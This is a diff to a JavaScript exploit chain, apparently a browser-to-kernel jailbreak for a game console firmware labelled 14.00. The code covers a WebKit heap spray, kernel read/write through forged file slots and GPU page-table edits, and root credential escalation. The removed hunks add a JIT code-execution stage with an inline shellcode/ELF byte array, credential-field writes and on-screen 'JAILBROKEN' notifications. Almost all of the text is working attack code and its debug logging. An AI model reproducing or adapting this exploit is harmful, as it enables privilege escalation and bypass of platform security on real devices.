@@ -25,14 +25,8 @@
 // probe730 — probe723 with arg/memory-write + raw getpid shellcode proof.
 // Shellcode: 48 89 37 (mov [rdi],rsi); b8 14 00 00 00 (mov eax,20); 0f 05 (syscall); c3 (ret)
 // Called with rdi=q.out1, rsi=0x1122334455667788. Verifies stage memory write and raw getpid eax.
-// probe730 — probe722 + mja00 JIT path (active ucred flags + jitshm 533/534/477 + shellcode call).
-// Runs before verify/restore while fake-file tableB is still live:
-//   jit_cred: read live active cred pointer from proc+0x40/0x44 via fake slots36/37.
-//   jit_read: read cred+0x68/0x6c, +0x80/+0x84/+0x88, +0x82 via slots7/8/9/17/18/19.
-//   jit_write: fchown slots20/21 to set cred+0x68 bits61/62 and cred+0x82 |=0x80; read back.
-//   jit_exec: jitshm_create(533,0,0x4000,7) -> jitshm_alias(534,fd,3) ->
-//             mmap RX(5) exec fd + RW(3) alias fd -> copy 6-byte shellcode via xferFd ->
-//             call RX page and capture eax (expect 0x41414141). Then verify/restore/cleanup.
+// probe732 removed probe730's jit_cred/jit_read/jit_write/jit_exec code-exec milestone: the
+// native stub replaces code-exec, so the per-hit jitshm create/write/run churn (webview OOM) is gone.
 // Keeps probe722 GPU-direct physical flags write + c2 tail fallback + unique slot flags bits8-15.
 // probe730 — probe721 with unique slot flags in bits8-15 (preserves low byte 0x7b FREAD/FWRITE).
 // Fixes failed fake-file ioctl/fchmod for slots whose index low bits cleared FREAD/FWRITE.
@@ -512,7 +506,6 @@ function poc_prepare() {
   q.opt = p731M(0x10);
   q.ts = p731M(0x10);
   q.out1 = p731M(0x10);
-  q.nbuf = p731M(0x1900);
   q.out2 = p731M(0x10);
   q.out3 = p731M(0x10);
   q.out4 = p731M(0x10);
@@ -594,15 +587,7 @@ function poc_prepare() {
   q.copyPTEAddr = 0n; q.copyLeafVal = 0n; q.copyPhys = 0n; q.copyOk = false; q.pageCopyOk = false;
   q.newPteTest = 0n; q.newPteS = 0n; q.newPteGpu = 0n; q.gpuMapRet = -1; q.gpuDirectOk = false; q.thrashTries = 0; q.remapRet = []; q.copyPTEValRead = 0n;
   q.vstep = ''; q.vmid = 0; q.vmidRec = 0n; q.vmidRoot = 0n; q.vmidLeafAddr = 0n; q.vmidLeafVal = 0n; q.vmidNewLeaf = 0n; q.vmidPatchRet = -1; q.vmRootEnt = 0n; q.vmPdpEnt = 0n; q.vmPdEnt = 0n;
-  q.jitDone = false; q.liveCred = 0n; q.liveCredLo = -1; q.liveCredHi = -1; q.liveCredOk = false;
-  q.jitC1Lo = -1; q.jitC1Hi = -1; q.jitA80 = -1; q.jitA84 = -1; q.jitA88 = -1; q.jitA82raw = -1; q.jitReadOk = false;
-  q.jitC1LoBack = -1; q.jitC1HiBack = -1; q.jitA82Back = -1; q.jitW1 = -1; q.jitW2 = -1; q.jitBitsOk = false;
-  q.jxStep = 'idle'; q.jxExecFd = -1; q.jxWriteFd = -1; q.jxRxAddr = -1; q.jxRwAddr = -1; q.jxEax = -2; q.jxOk = false; q.jxWrote = false; q.jxCopied = false;
-  q.jxMem = 0n; q.jxMemOk = false; q.jxRet = 0n; q.jxRetOk = false; q.jxPidOk = false; q.jxFunc = 0; q.notifyPtr = 0; q.notifyPrep = false; q.jxNotifyOk = false;
-  q.notifiedJB = false; q.notifiedELF = false;
-  q.ctxPtr = 0; q.ctxPrep = false; q.jxEntry = 0; q.jxSumOk = false;
-  q.elfOk = false; q.elfMagic = 0; q.elfEntry = 0; q.elfPhnum = 0; q.elfPfilesz = 0;
-  // probe731 payload_args + multi-segment ELF loader state.
+  // probe732 native-stub ELF loader state (jit code-exec milestone removed).
   // LAZY: the 111KB ELF is fetched+parsed in p731AfterKRW (post-hit), NOT here, so the
   // WebKit RCE calibration spray runs on a clean, unfragmented heap (matches probe730).
   q.elfBytes = null;
@@ -663,9 +648,6 @@ function p731StartWalk(q, label, va) {
   q.idx = { pml4: Number((S >> 39n) & 0x1ffn), pdpt: Number((S >> 30n) & 0x1ffn), pd: Number((S >> 21n) & 0x1ffn), pt: Number((S >> 12n) & 0x1ffn) };
   q.walkStep = 'pml4e';
   q.dynAddr = BigInt.asUintN(64, q.pml4 + BigInt(q.idx.pml4 * 8));
-}
-function p731JitEligible(q) {
-  return (q.rootOk && q.curProc !== 0n && q.curProc >= 0xffff800000000000n && q.hitFd >= 0 && q.twentyTwo && !q.jitDone);
 }
 function p731RecordLeaf(q, entry, level, addr, phys) {
   if (q.walkLabel === 'S') {
@@ -1123,84 +1105,6 @@ function poc_run() {
       calls.push(p731S(25, [], 'euidR2'));
       calls.push(p731S(47, [], 'gidR2'));
       calls.push(p731S(43, [], 'egidR2'));
-    } else if (q.phase === 'jit_cred') {
-      try {
-        const cur = read_buffer(q.srcBuf, P731_SZ);
-        const np = new Uint8Array(P731_SZ); np.set(cur, 0);
-        p731PutU64(np, q.slotOffs[36], BigInt.asUintN(64, q.curProc + 0x40n - 0xbcn));
-        p731PutU64(np, q.slotOffs[37], BigInt.asUintN(64, q.curProc + 0x44n - 0xbcn));
-        write_buffer(q.srcBuf, np);
-      } catch (e) {}
-      p731PushSrc(q, calls, q.srcBuf, 'jc');
-      calls.push(p731S(4, [q.sv0, q.pm4W24, 0x1c], 'jcCmdW'));
-      calls.push(p731S(3, [q.sv1, P731_CMD, 0x1c], 'jcCmdR'));
-      calls.push(p731S(54, [q.gcFd, P731_GC_SUBMIT, q.submitBufW], 'jcSubmit'));
-      calls.push(p731S(240, [q.sleep50, 0], 'jcSleep'));
-      calls.push(p731S(54, [q.hitFd + 36, 0x4004a101, q.out1], 'jcLo'));
-      calls.push(p731S(54, [q.hitFd + 37, 0x4004a101, q.out2], 'jcHi'));
-    } else if (q.phase === 'jit_read') {
-      try {
-        const cur = read_buffer(q.srcBuf, P731_SZ);
-        const np = new Uint8Array(P731_SZ); np.set(cur, 0);
-        const lc = q.liveCred;
-        p731PutU64(np, q.slotOffs[7], BigInt.asUintN(64, lc + 0x68n - 0xbcn));
-        p731PutU64(np, q.slotOffs[8], BigInt.asUintN(64, lc + 0x6cn - 0xbcn));
-        p731PutU64(np, q.slotOffs[9], BigInt.asUintN(64, lc + 0x80n - 0xbcn));
-        p731PutU64(np, q.slotOffs[17], BigInt.asUintN(64, lc + 0x84n - 0xbcn));
-        p731PutU64(np, q.slotOffs[18], BigInt.asUintN(64, lc + 0x88n - 0xbcn));
-        p731PutU64(np, q.slotOffs[19], BigInt.asUintN(64, lc + 0x82n - 0xbcn));
-        write_buffer(q.srcBuf, np);
-      } catch (e) {}
-      p731PushSrc(q, calls, q.srcBuf, 'jr');
-      calls.push(p731S(4, [q.sv0, q.pm4W24, 0x1c], 'jrCmdW'));
-      calls.push(p731S(3, [q.sv1, P731_CMD, 0x1c], 'jrCmdR'));
-      calls.push(p731S(54, [q.gcFd, P731_GC_SUBMIT, q.submitBufW], 'jrSubmit'));
-      calls.push(p731S(240, [q.sleep50, 0], 'jrSleep'));
-      calls.push(p731S(54, [q.hitFd + 7, 0x4004a101, q.out1], 'jrC1Lo'));
-      calls.push(p731S(54, [q.hitFd + 8, 0x4004a101, q.out2], 'jrC1Hi'));
-      calls.push(p731S(54, [q.hitFd + 9, 0x4004a101, q.out3], 'jrA80'));
-      calls.push(p731S(54, [q.hitFd + 17, 0x4004a101, q.out4], 'jrA84'));
-      calls.push(p731S(54, [q.hitFd + 18, 0x4004a101, q.out5], 'jrA88'));
-      calls.push(p731S(54, [q.hitFd + 19, 0x4004a101, q.out6], 'jrA82'));
-    } else if (q.phase === 'jit_write') {
-      try {
-        const cur = read_buffer(q.srcBuf, P731_SZ);
-        const np = new Uint8Array(P731_SZ); np.set(cur, 0);
-        const lc = q.liveCred;
-        p731PutU64(np, q.slotOffs[20], BigInt.asUintN(64, lc + 0x68n - 0x14n));
-        p731PutU64(np, q.slotOffs[21], BigInt.asUintN(64, lc + 0x82n - 0x14n));
-        write_buffer(q.srcBuf, np);
-      } catch (e) {}
-      p731PushSrc(q, calls, q.srcBuf, 'jw');
-      calls.push(p731S(4, [q.sv0, q.pm4W24, 0x1c], 'jwCmdW'));
-      calls.push(p731S(3, [q.sv1, P731_CMD, 0x1c], 'jwCmdR'));
-      calls.push(p731S(54, [q.gcFd, P731_GC_SUBMIT, q.submitBufW], 'jwSubmit'));
-      calls.push(p731S(240, [q.sleep50, 0], 'jwSleep'));
-      const jwC1Lo = q.jitC1Lo >>> 0;
-      const jwC1Hi = ((q.jitC1Hi >>> 0) | 0x60000000) >>> 0;
-      const jwA82 = ((((q.jitA80 >>> 0) >>> 16) | (((q.jitA84 >>> 0) & 0xffff) << 16)) | 0x80) >>> 0;
-      const jwA86 = (((q.jitA84 >>> 0) >>> 16) | (((q.jitA88 >>> 0) & 0xffff) << 16)) >>> 0;
-      calls.push(p731S(123, [q.hitFd + 20, jwC1Lo, jwC1Hi], 'jwW1'));
-      calls.push(p731S(123, [q.hitFd + 21, jwA82, jwA86], 'jwW2'));
-      calls.push(p731S(54, [q.hitFd + 7, 0x4004a101, q.out1], 'jwRbLo'));
-      calls.push(p731S(54, [q.hitFd + 8, 0x4004a101, q.out2], 'jwRbHi'));
-      calls.push(p731S(54, [q.hitFd + 19, 0x4004a101, q.out3], 'jwRbA82'));
-    } else if (q.phase === 'jit_exec') {
-      if (q.jxStep === 'create') {
-        calls.push(p731S(533, [0, P731_SZ, 7], 'jxCreate'));
-      } else if (q.jxStep === 'alias') {
-        calls.push(p731S(534, [q.jxExecFd, 3], 'jxAlias'));
-      } else if (q.jxStep === 'map') {
-        calls.push(p731S(477, [0, P731_SZ, 5, 1, q.jxExecFd, 0], 'jxMapX'));
-        calls.push(p731S(477, [0, P731_SZ, 3, 1, q.jxWriteFd, 0], 'jxMapW'));
-      } else if (q.jxStep === 'write') {
-        calls.push(p731S(478, [q.xferFd, 0, 0], 'jxWSeek1'));
-        calls.push(p731S(4, [q.xferFd, q.srcBuf, P731_BLOB_LEN], 'jxWWrite'));
-        calls.push(p731S(478, [q.xferFd, 0, 0], 'jxWSeek2'));
-        calls.push(p731S(3, [q.xferFd, q.jxRwAddr, P731_BLOB_LEN], 'jxWRead'));
-      } else if (q.jxStep === 'call') {
-        calls.push({ address: q.jxEntry, args: [q.ctxPtr], tag: 'jxCall' });
-      }
     } else if (q.phase === 'elf') {
       const es = q.es;
       if (es === 'sock') {
@@ -1259,31 +1163,6 @@ function poc_run() {
       }
     } else if (q.phase === 'cleanup') {
       q.cleanupN = 0;
-      // On-screen milestone toasts (fire once, only after confirmed success; cleanup runs after
-      // the debug-menu write and ELF run, so a notify fault cannot undo what already landed).
-      if (!q.notifiedJB && q.verifyOk && q.nbuf) {
-        q.notifiedJB = true;
-        try {
-          write_buffer(q.nbuf, new Uint8Array(0xc30));
-          write32(q.nbuf + 0x10, 0xffffffff);
-          write32(q.nbuf + 0x2c, 1);
-          write_string(q.nbuf + 0x2d, 'FORGE 14.00 JAILBROKEN - root + kernel R/W + Debug Settings');
-          write_string(q.nbuf + 0x42d, 'cxml://psnotification/tex_icon_system');
-          calls.push({ address: native_context.targets.notify_fn, args: [0, q.nbuf, 0xc30, 0], tag: 'notifyJB' });
-        } catch (e) {}
-      }
-      if (!q.notifiedELF && q.elfOk && q.jxOk && q.nbuf) {
-        q.notifiedELF = true;
-        try {
-          const nb = q.nbuf + 0xc30;
-          write_buffer(nb, new Uint8Array(0xc30));
-          write32(nb + 0x10, 0xffffffff);
-          write32(nb + 0x2c, 1);
-          write_string(nb + 0x2d, 'FORGE ELF LOADER UP - homebrew running on 14.00');
-          write_string(nb + 0x42d, 'cxml://psnotification/tex_icon_system');
-          calls.push({ address: native_context.targets.notify_fn, args: [0, nb, 0xc30, 0], tag: 'notifyELF' });
-        } catch (e) {}
-      }
       if (q.closeEnabled && q.cleanupCur <= q.cleanupEnd) {
         const n = Math.min(P731_CLOSE_PER_ROUND, q.cleanupEnd - q.cleanupCur + 1);
         q.cleanupStartUsed = q.cleanupCur;
@@ -1827,7 +1706,7 @@ function poc_done() {
       const restRet = rv('gcRest'), xw = rv('gcXW'), xr = rv('gcXR'), cw = rv('gcCmdW'), cr = rv('gcCmdR'), sub = rv('gcSubmit'), slp = rv('gcSleep');
       q.gpuDirectOk = !!match;
       q.writeRet = (q.gpuMapRet === 0 && restRet === 0 && xw === 0x1000 && xr === 0x1000) ? [0, 0, 0, 0] : [q.gpuMapRet, restRet, xw, xr];
-      q.phase = match ? (p731JitEligible(q) ? 'jit_cred' : p731AfterKRW(q)) : 'remap_write';
+      q.phase = match ? p731AfterKRW(q) : 'remap_write';
       const h64 = (x) => '0x' + BigInt.asUintN(64, x).toString(16).padStart(16, '0');
       p731Sync('P731G2', `ret=${q.gpuMapRet},${restRet},${xw},${xr},${cw},${cr},${sub},${slp}|postSf=${h64(post[0])}|postT=${h64(post[1])}|postQa=${h64(post[2])}|postUt=${h64(post[3])}|newSf=${h64(q.flagsNew[0])}|newT=${h64(q.flagsNew[1])}|newQa=${h64(q.flagsNew[2])}|newUt=${h64(q.flagsNew[3])}|match=${match ? 1 : 0}|phase=${q.phase}|err=${err}`);
       return false;
@@ -1873,14 +1752,14 @@ function poc_done() {
       if (ph === 'remap_write') {
         const mapRet = rv('rbMap'), mapBig = rv('rbMapBig'), thr = rv('rbThrash'), wrPage = rv('rwR1'), w1 = rv('rwW1');
         q.writeRet = (mapRet === 0 && wrPage === 0x1000 && w1 === 0x1000) ? [0, 0, 0, 0] : [mapRet, wrPage, w1, 1];
-        p731Sync('P731RB', `pteSAddr=${h64(q.pteSAddr)}|newPteS=${h64(q.newPteS)}|ret=${mapRet},${wrPage},${w1},${mapBig},${thr}|postSf=${h64(post[0])}|postT=${h64(post[1])}|postQa=${h64(post[2])}|postUt=${h64(post[3])}|newSf=${h64(q.flagsNew[0])}|newT=${h64(q.flagsNew[1])}|newQa=${h64(q.flagsNew[2])}|newUt=${h64(q.flagsNew[3])}|match=${match ? 1 : 0}|phase=${match ? (p731JitEligible(q) ? 'jit_cred' : 'verify') : (q.thrashTries < 3 ? 'thrash_more' : 'verify')}|err=${err}`);
-        if (match) q.phase = p731JitEligible(q) ? 'jit_cred' : p731AfterKRW(q);
+        p731Sync('P731RB', `pteSAddr=${h64(q.pteSAddr)}|newPteS=${h64(q.newPteS)}|ret=${mapRet},${wrPage},${w1},${mapBig},${thr}|postSf=${h64(post[0])}|postT=${h64(post[1])}|postQa=${h64(post[2])}|postUt=${h64(post[3])}|newSf=${h64(q.flagsNew[0])}|newT=${h64(q.flagsNew[1])}|newQa=${h64(q.flagsNew[2])}|newUt=${h64(q.flagsNew[3])}|match=${match ? 1 : 0}|phase=${match ? 'verify' : (q.thrashTries < 3 ? 'thrash_more' : 'verify')}|err=${err}`);
+        if (match) q.phase = p731AfterKRW(q);
         else if (q.thrashTries < 3) { q.thrashTries++; q.phase = 'thrash_more'; }
         else q.phase = 'verify';
       } else {
         const thr = rv('tmThrash');
         p731Sync('P731B2', `thr=${thr}|postSf=${h64(post[0])}|postT=${h64(post[1])}|postQa=${h64(post[2])}|postUt=${h64(post[3])}|newSf=${h64(q.flagsNew[0])}|newT=${h64(q.flagsNew[1])}|newQa=${h64(q.flagsNew[2])}|newUt=${h64(q.flagsNew[3])}|match=${match ? 1 : 0}|tries=${q.thrashTries}|err=${err}`);
-        if (match) q.phase = p731JitEligible(q) ? 'jit_cred' : p731AfterKRW(q);
+        if (match) q.phase = p731AfterKRW(q);
         else if (q.thrashTries < 3) { q.thrashTries++; q.phase = 'thrash_more'; }
         else q.phase = 'verify';
       }
@@ -1890,7 +1769,7 @@ function poc_done() {
       const err = p731ReadErrno(v, q);
       const r = [rv('wr0'), rv('wr1'), rv('wr2'), rv('wr3')];
       q.writeRet = r;
-      q.phase = p731JitEligible(q) ? 'jit_cred' : p731AfterKRW(q);
+      q.phase = p731AfterKRW(q);
       p731Sync('P731M', `ret=${r.join(',')}|alias=${q.dmapAlias.toString(16)}|phase=${q.phase}|err=${err}`);
       return false;
     }
@@ -1960,158 +1839,6 @@ function poc_done() {
         p731Sync('P731R', `alias=${q.dmapAlias.toString(16)}|restore=${rs},${rw},${rs2},${rr},${rcw},${rcr},${rsub},${rslp}|restoreOk=${restoreOk ? 1 : 0}|uidR=${uidR}|euidR=${euidR}|gidR=${gidR}|egidR=${egidR}|rootFinal=${q.dbgRootFinal ? 1 : 0}|err=${err}`);
       }
       q.phase = 'cleanup';
-      return false;
-    }
-    if (ph === 'jit_cred') {
-      const err = p731ReadErrno(v, q);
-      let lo = -1, hi = -1;
-      try { const b = read_memory(q.out1, 4, 'P731JCLO'); lo = p731U32(b, 0); } catch (e) {}
-      try { const b = read_memory(q.out2, 4, 'P731JCHI'); hi = p731U32(b, 0); } catch (e) {}
-      q.liveCredLo = lo; q.liveCredHi = hi;
-      const lc = (lo >= 0 && hi >= 0) ? (BigInt(lo >>> 0) | (BigInt(hi >>> 0) << 32n)) : 0n;
-      q.liveCred = lc;
-      q.liveCredOk = (lo >= 0 && hi >= 0 && lc >= 0xffff800000000000n && lc < 0xffffffffffffffffn && (lc & 7n) === 0n);
-      q.phase = q.liveCredOk ? 'jit_read' : 'verify';
-      p731Sync('P731J0', `proc=0x${q.curProc.toString(16)}|pucredAt=0x${BigInt.asUintN(64, q.curProc + 0x40n).toString(16)}|liveCred=0x${lc.toString(16)}|oldCred=0x${q.cred.toString(16)}|same=${(lc === q.cred && lc !== 0n) ? 1 : 0}|rd=${rv('jcLo')},${rv('jcHi')}|ok=${q.liveCredOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
-      return false;
-    }
-    if (ph === 'jit_read') {
-      const err = p731ReadErrno(v, q);
-      let c1lo = -1, c1hi = -1, a80 = -1, a84 = -1, a88 = -1, a82 = -1;
-      try { const b = read_memory(q.out1, 4, 'P731JC1L'); c1lo = p731U32(b, 0); } catch (e) {}
-      try { const b = read_memory(q.out2, 4, 'P731JC1H'); c1hi = p731U32(b, 0); } catch (e) {}
-      try { const b = read_memory(q.out3, 4, 'P731JA80'); a80 = p731U32(b, 0); } catch (e) {}
-      try { const b = read_memory(q.out4, 4, 'P731JA84'); a84 = p731U32(b, 0); } catch (e) {}
-      try { const b = read_memory(q.out5, 4, 'P731JA88'); a88 = p731U32(b, 0); } catch (e) {}
-      try { const b = read_memory(q.out6, 4, 'P731JA82'); a82 = p731U32(b, 0); } catch (e) {}
-      q.jitC1Lo = c1lo >>> 0; q.jitC1Hi = c1hi >>> 0; q.jitA80 = a80 >>> 0; q.jitA84 = a84 >>> 0; q.jitA88 = a88 >>> 0; q.jitA82raw = a82 >>> 0;
-      const rds = [rv('jrC1Lo'), rv('jrC1Hi'), rv('jrA80'), rv('jrA84'), rv('jrA88'), rv('jrA82')];
-      q.jitReadOk = (rds.every((x) => x === 0) && c1lo >= 0 && c1hi >= 0 && a80 >= 0 && a84 >= 0 && a88 >= 0 && a82 >= 0);
-      q.phase = q.jitReadOk ? 'jit_write' : 'verify';
-      const hx = (x, n) => (x >>> 0).toString(16).padStart(n, '0');
-      p731Sync('P731J1', `cred=0x${q.liveCred.toString(16)}|c1=0x${hx(c1hi, 8)}${hx(c1lo, 8)}|a80=0x${hx(a80, 8)}|a84=0x${hx(a84, 8)}|a88=0x${hx(a88, 8)}|a82=0x${hx(a82, 8)}|rd=${rds.join(',')}|ok=${q.jitReadOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
-      return false;
-    }
-    if (ph === 'jit_write') {
-      const err = p731ReadErrno(v, q);
-      let hb = -1, a82b = -1, lb = -1;
-      try { const b = read_memory(q.out1, 4, 'P731JWRL'); lb = p731U32(b, 0); } catch (e) {}
-      try { const b = read_memory(q.out2, 4, 'P731JWRH'); hb = p731U32(b, 0); } catch (e) {}
-      try { const b = read_memory(q.out3, 4, 'P731JWRA'); a82b = p731U32(b, 0); } catch (e) {}
-      const w1 = rv('jwW1'), w2 = rv('jwW2');
-      q.jitW1 = w1; q.jitW2 = w2; q.jitC1LoBack = lb >>> 0; q.jitC1HiBack = hb >>> 0; q.jitA82Back = a82b >>> 0;
-      const hiByte = ((hb >>> 0) >>> 24) & 0xff;
-      q.jitBitsOk = (w1 === 0 && w2 === 0 && (hiByte & 0x60) === 0x60 && (a82b & 0x80) !== 0);
-      q.jxStep = 'create';
-      q.phase = 'jit_exec';
-      const hx = (x, n) => (x >>> 0).toString(16).padStart(n, '0');
-      p731Sync('P731J2', `w1=${w1}|w2=${w2}|hiBefore=0x${hx(q.jitC1Hi, 8)}|hiAfter=0x${hx(hb, 8)}|b6f=0x${hx(hiByte, 2)}|bit61=${(hiByte & 0x20) ? 1 : 0}|bit62=${(hiByte & 0x40) ? 1 : 0}|a82=0x${hx(a82b, 8)}|exec80=${(a82b & 0x80) ? 1 : 0}|bitsOk=${q.jitBitsOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
-      return false;
-    }
-    if (ph === 'jit_exec') {
-      const err = p731ReadErrno(v, q);
-      const toVerify = () => { q.jitDone = true; q.jxStep = 'done'; q.phase = p731AfterKRW(q); };
-      if (q.jxStep === 'create') {
-        q.jxExecFd = rv('jxCreate');
-        if (q.jxExecFd >= 0) q.jxStep = 'alias'; else toVerify();
-        p731Sync('P731JX', `step=create|execFd=${q.jxExecFd}|err=${err}|next=${q.jxStep}|phase=${q.phase}`);
-        return false;
-      }
-      if (q.jxStep === 'alias') {
-        q.jxWriteFd = rv('jxAlias');
-        if (q.jxWriteFd >= 0) q.jxStep = 'map'; else toVerify();
-        p731Sync('P731JX', `step=alias|execFd=${q.jxExecFd}|writeFd=${q.jxWriteFd}|err=${err}|next=${q.jxStep}|phase=${q.phase}`);
-        return false;
-      }
-      if (q.jxStep === 'map') {
-        q.jxRxAddr = rv('jxMapX'); q.jxRwAddr = rv('jxMapW');
-        const rxOk = Number.isSafeInteger(q.jxRxAddr) && q.jxRxAddr > 0x1000 && q.jxRxAddr < 0x20000000000000;
-        const rwOk = Number.isSafeInteger(q.jxRwAddr) && q.jxRwAddr > 0x1000 && q.jxRwAddr < 0x20000000000000;
-        if (rxOk && rwOk) {
-          try {
-            const elfBytes = new Uint8Array([0x7f,0x45,0x4c,0x46,0x02,0x01,0x01,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x02,0x00,0x3e,0x00,0x01,0x00,0x00,0x00,0x90,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x40,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x40,0x00,0x38,0x00,0x01,0x00,0x40,0x00,0x00,0x00,0x00,0x00,0x01,0x00,0x00,0x00,0x05,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x5a,0x01,0x00,0x00,0x00,0x00,0x00,0x00,0x5a,0x01,0x00,0x00,0x00,0x00,0x00,0x00,0x00,0x10,0x00,0x00,0x00,0x00,0x00,0x00,0x90,0x90,0x90,0x90,0x90,0x90,0x90,0x90,0x48,0x89,0xf0,0xff,0xe7,0x0f,0x0b,0x66,0x0f,0x1f,0x84,0x00,0x00,0x00,0x00,0x00,0x41,0x54,0x55,0x48,0x89,0xfd,0x53,0x48,0x83,0xec,0x20,0x48,0x8b,0x07,0x4c,0x8b,0x67,0x08,0x49,0x89,0x04,0x24,0x48,0x8b,0x47,0x48,0x48,0x89,0x44,0x24,0x18,0x48,0x8b,0x5c,0x24,0x18,0x48,0x85,0xdb,0x74,0x15,0xb8,0x01,0x00,0x00,0x00,0x31,0xdb,0x48,0x01,0xc3,0x48,0x83,0xc0,0x01,0x48,0x39,0x44,0x24,0x18,0x73,0xf2,0x48,0x89,0x5d,0x50,0x48,0x8b,0x7d,0x18,0xbe,0x14,0x00,0x00,0x00,0xe8,0xa0,0xff,0xff,0xff,0x48,0x89,0x45,0x38,0x49,0x89,0xc0,0x48,0x8b,0x45,0x20,0x48,0x85,0xc0,0x75,0x20,0x48,0xc7,0x45,0x40,0x63,0x00,0x00,0x00,0x49,0x8b,0x04,0x24,0x48,0x89,0x45,0x10,0xb8,0xef,0xbe,0xad,0xde,0x48,0x83,0xc4,0x20,0x5b,0x5d,0x41,0x5c,0xc3,0x66,0x90,0x4c,0x89,0x44,0x24,0x08,0xba,0x30,0x0c,0x00,0x00,0x48,0x8b,0x75,0x28,0x31,0xc9,0x31,0xff,0xff,0xd0,0x4c,0x8b,0x44,0x24,0x08,0x48,0x89,0x45,0x40,0x49,0x8b,0x14,0x24,0x48,0x89,0x55,0x10,0x4c,0x39,0x45,0x30,0x75,0xc5,0x48,0x85,0xc0,0x75,0xc0,0x48,0x39,0x5d,0x58,0x75,0xba,0x48,0x3b,0x55,0x00,0xb8,0x45,0x4d,0x4f,0x48,0xba,0xef,0xbe,0xad,0xde,0x48,0x0f,0x45,0xc2,0xeb,0xab]);
-            write_buffer(q.srcBuf, elfBytes); q.jxWrote = true;
-            const dv = new DataView(elfBytes.buffer, elfBytes.byteOffset, elfBytes.byteLength);
-            const magic = (elfBytes[0] | (elfBytes[1] << 8) | (elfBytes[2] << 16) | (elfBytes[3] << 24)) >>> 0;
-            const etype = dv.getUint16(0x10, true), mach = dv.getUint16(0x12, true);
-            const entry = dv.getUint32(0x18, true) + dv.getUint32(0x1c, true) * 4294967296;
-            const phoff = dv.getUint32(0x20, true) + dv.getUint32(0x24, true) * 4294967296;
-            const phentsize = dv.getUint16(0x36, true), phnum = dv.getUint16(0x38, true);
-            q.elfMagic = magic; q.elfEntry = entry; q.elfPhnum = phnum;
-            let ok = (magic === 0x464c457f && etype === 2 && mach === 62 && phentsize === 56 && phnum >= 1 && entry > 0 && entry < P731_SZ);
-            let pfilesz = 0, pvaddr = 0, poff = 0;
-            if (ok) {
-              const ptype = dv.getUint32(phoff, true);
-              poff = dv.getUint32(phoff + 0x08, true) + dv.getUint32(phoff + 0x0c, true) * 4294967296;
-              pvaddr = dv.getUint32(phoff + 0x10, true) + dv.getUint32(phoff + 0x14, true) * 4294967296;
-              pfilesz = dv.getUint32(phoff + 0x20, true) + dv.getUint32(phoff + 0x24, true) * 4294967296;
-              const pmemsz = dv.getUint32(phoff + 0x28, true) + dv.getUint32(phoff + 0x2c, true) * 4294967296;
-              ok = (ptype === 1 && poff === 0 && pvaddr === 0 && pfilesz <= P731_BLOB_LEN && pmemsz <= P731_SZ);
-            }
-            q.elfOk = ok; q.elfPfilesz = pfilesz;
-            q.jxEntry = ok ? (q.jxRxAddr + (entry - pvaddr)) : 0;
-          } catch (e) { q.jxWrote = false; q.elfOk = false; q.jxEntry = 0; }
-          try {
-            const rp = q.srcBuf + 0x1000;
-            q.notifyPtr = rp;
-            write_buffer(rp, new Uint8Array(0xc30));
-            write32(rp + 0x10, 0xffffffff);
-            write32(rp + 0x2c, 1);
-            write_string(rp + 0x2d, 'FORGE ELF HOME');
-            write_string(rp + 0x42d, 'cxml://psnotification/tex_icon_system');
-            q.notifyPrep = true;
-          } catch (e) { q.notifyPrep = false; }
-          try {
-            const cp = q.srcBuf + P731_CTX_OFF;
-            q.ctxPtr = cp;
-            write_buffer(cp, new Uint8Array(0x60));
-            write64(cp + 0x00, P731_MAGIC);
-            write64(cp + 0x08, q.out1);
-            write64(cp + 0x18, native_context.targets.syscall_wrapper);
-            write64(cp + 0x20, native_context.targets.notify_fn);
-            write64(cp + 0x28, q.notifyPtr);
-            write64(cp + 0x30, q.pid);
-            write64(cp + 0x48, 1000);
-            write64(cp + 0x58, 500500);
-            q.ctxPrep = true;
-          } catch (e) { q.ctxPrep = false; }
-          if (q.jxWrote && q.notifyPrep && q.ctxPrep && q.elfOk) q.jxStep = 'write'; else toVerify();
-        } else toVerify();
-        p731Sync('P731JX', `step=map|rx=0x${q.jxRxAddr.toString(16)}|rw=0x${q.jxRwAddr.toString(16)}|rxOk=${rxOk ? 1 : 0}|rwOk=${rwOk ? 1 : 0}|wrote=${q.jxWrote ? 1 : 0}|elfOk=${q.elfOk ? 1 : 0}|eEntry=0x${q.elfEntry.toString(16)}|ePh=${q.elfPhnum}|pFilesz=0x${q.elfPfilesz.toString(16)}|nprep=${q.notifyPrep ? 1 : 0}|cprep=${q.ctxPrep ? 1 : 0}|ctx=0x${q.ctxPtr.toString(16)}|entry=0x${q.jxEntry.toString(16)}|err=${err}|next=${q.jxStep}|phase=${q.phase}`);
-        return false;
-      }
-      if (q.jxStep === 'write') {
-        const s1 = rv('jxWSeek1'), ww = rv('jxWWrite'), s2 = rv('jxWSeek2'), rr = rv('jxWRead');
-        q.jxCopied = (s1 === 0 && ww === P731_BLOB_LEN && s2 === 0 && rr === P731_BLOB_LEN);
-        if (q.jxCopied) q.jxStep = 'call'; else toVerify();
-        p731Sync('P731JX', `step=write|seek=${s1},${s2}|w=${ww}|r=${rr}|ok=${q.jxCopied ? 1 : 0}|rw=0x${q.jxRwAddr.toString(16)}|err=${err}|next=${q.jxStep}|phase=${q.phase}`);
-        return false;
-      }
-      if (q.jxStep === 'call') {
-        const raw = v[q.ridx['jxCall']];
-        const raw64 = (raw === null || raw === undefined) ? 0n : BigInt.asUintN(64, raw);
-        const eax = rv('jxCall');
-        q.jxEax = eax; q.jxRet = raw64;
-        let mem = 0n;
-        try { const b = read_memory(q.out1, 8, 'P731JXMEM'); mem = p731U64(b, 0); } catch (e) {}
-        let magicOut = 0n, pidRet = 0n, notifyRet = 0n, sum = 0n;
-        try {
-          const b = read_memory(q.ctxPtr, 0x60, 'P731CTX');
-          magicOut = p731U64(b, 0x10); pidRet = p731U64(b, 0x38); notifyRet = p731U64(b, 0x40); sum = p731U64(b, 0x50);
-        } catch (e) {}
